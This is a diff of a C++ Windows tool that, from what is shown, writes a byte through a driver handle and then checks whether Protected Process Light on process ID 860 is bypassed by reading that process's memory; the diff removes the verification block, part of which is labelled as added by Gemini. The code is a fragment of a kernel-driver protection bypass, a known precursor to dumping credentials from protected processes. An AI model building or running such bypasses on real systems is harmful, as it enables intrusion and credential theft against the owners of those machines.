@@ -272,37 +272,8 @@ int main()
 
     std::puts("[+] Byte overwritten successfully.");
 
-    Sleep(500);
-
-    HANDLE hVictim = OpenProcess(PROCESS_QUERY_INFORMATION | PROCESS_VM_READ,
-                                 FALSE, (DWORD) 860);
-                                 
-    if (!hVictim)
-        throw std::runtime_error("OpenProcess(" +
-                                 std::to_string(860) +
-                                 ") failed: " +
-                                 std::to_string(GetLastError()));
-
-    std::printf("[*] hVictim handle value : 0x%04X\n",
-                static_cast<unsigned>(reinterpret_cast<uintptr_t>(hVictim)));
-     //   -------------GEMINI ADDED ---------------------------
-     
-    SIZE_T bytesRead = 0;
-    char buffer[1024];
-    // Attempt to read the very beginning of the target process memory space
-    if (ReadProcessMemory(hVictim, GetModuleBaseAddress(860), buffer, sizeof(buffer), &bytesRead)) {
-    std::printf("[+] Success: Memory is genuinely readable. PPL is inactive/bypassed.\n");
-    } else {
-    std::printf("[-] Failed to read memory. Error: %lu\n", GetLastError());
-    }
-
-
-    /* 6 ── (Optional) verify by reading back via a second handle lookup
-     *       — you would need an arbitrary-read primitive for that,
-     *       which this driver does not expose; trust the NTSTATUS == 0. */
 
     CloseHandle(hDev);
-    CloseHandle(hVictim);
         std::cout << "\nExecution finished. Press Enter to close this window..." << std::endl;
     std::cin.get();
     return 0;
